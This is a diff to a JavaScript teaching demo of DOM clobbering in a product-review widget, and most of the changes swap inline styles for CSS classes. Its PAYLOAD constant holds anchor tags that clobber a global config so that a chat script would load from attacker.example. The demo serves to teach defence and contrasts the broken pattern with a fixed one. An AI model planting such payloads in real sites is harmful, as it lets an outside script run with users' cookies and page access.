@@ -1,7 +1,4 @@
 import { wireToggleDemo } from './_demo-utils.js';
-
-const OK = 'var(--casebook-ok)';
-const BAD = 'var(--casebook-critical)';
 const PAYLOAD = 'Love this lamp! <a id="cbDemoConfig"></a><a id="cbDemoConfig" name="cdn" href="https://attacker.example/x">More photos</a>';
 const TAGS = new Set(['A', 'B', 'I', 'EM', 'STRONG', 'P', 'BR', 'CODE']);
 const CONFIG = Object.freeze({ cdn: 'https://cdn.shop.example' });
@@ -29,14 +26,14 @@ function sanitize(html, mode) {
 
 function setup(vp, mode) {
   vp.innerHTML = `
-    <label style="display:block;font-size:13px;color:var(--casebook-ink);">Review text (HTML allowed)
-      <textarea data-input rows="3" style="display:block;width:100%;box-sizing:border-box;margin-top:4px;padding:8px;border:1px solid var(--casebook-border);border-radius:6px;font:12px/1.5 ui-monospace,monospace;background:var(--casebook-bg);color:var(--casebook-ink);"></textarea>
+    <label class="dk-block dk-fs-13 dk-ink">Review text (HTML allowed)
+      <textarea class="dk-block dk-w-full dk-border-box dk-mt-4 dk-p-8 dk-border dk-r-6 dk-font-12-1-5-ui-monospace-monospace dk-bg dk-ink" data-input rows="3"></textarea>
     </label>
     <div class="dk-flex dk-wrap dk-gap-8 dk-mt-8">
       <button class="dk-btn" type="button" data-post>Post review</button>
       <button class="dk-btn" type="button" data-chat>Open chat</button>
     </div>
-    <div data-reviews aria-label="Posted reviews" style="margin-top:10px;padding:8px 10px;min-height:24px;border:1px solid var(--casebook-border);border-radius:8px;font-size:13px;color:var(--casebook-ink);"></div>
+    <div class="dk-mt-10 dk-p-8-10 dk-min-h-24 dk-border dk-r-8 dk-fs-13 dk-ink" data-reviews role="group" aria-label="Posted reviews"></div>
     <pre class="dk-m-t10 dk-p-8-10 dk-border dk-r-8 dk-fs-12 dk-overflow-auto"><code>${mode === 'broken'
       ? 'const cfg = window.cbDemoConfig || { cdn: \'https://cdn.shop.example\' };\nloadScript(cfg.cdn + \'/chat.js\');'
       : 'import { CONFIG } from \'./config.js\';\nloadScript(CONFIG.cdn + \'/chat.js\');'}</code></pre>
@@ -58,7 +55,7 @@ function setup(vp, mode) {
     const safe = src.startsWith(CONFIG.cdn + '/');
     const g = window.cbDemoConfig;
     const what = !g ? 'undefined' : g instanceof HTMLCollection ? `an HTMLCollection of ${g.length} elements` : `a &lt;${g.tagName.toLowerCase()}&gt; element`;
-    $('[data-out]').innerHTML = `<code>window.cbDemoConfig</code> is ${what}.<br>Chat would load: <strong style="color:${safe ? OK : BAD};word-break:break-all;">${esc(src)}</strong>${safe ? '' : '<br>That is a script from the reviewer\'s server, running with your page\'s cookies and DOM. (Nothing was loaded here.)'}`;
+    $('[data-out]').innerHTML = `<code>window.cbDemoConfig</code> is ${what}.<br>Chat would load: <strong class="${safe ? 'dk-ok' : 'dk-bad'} dk-word-break-break-all">${esc(src)}</strong>${safe ? '' : '<br>That is a script from the reviewer\'s server, running with your page\'s cookies and DOM. (Nothing was loaded here.)'}`;
   });
 }
 
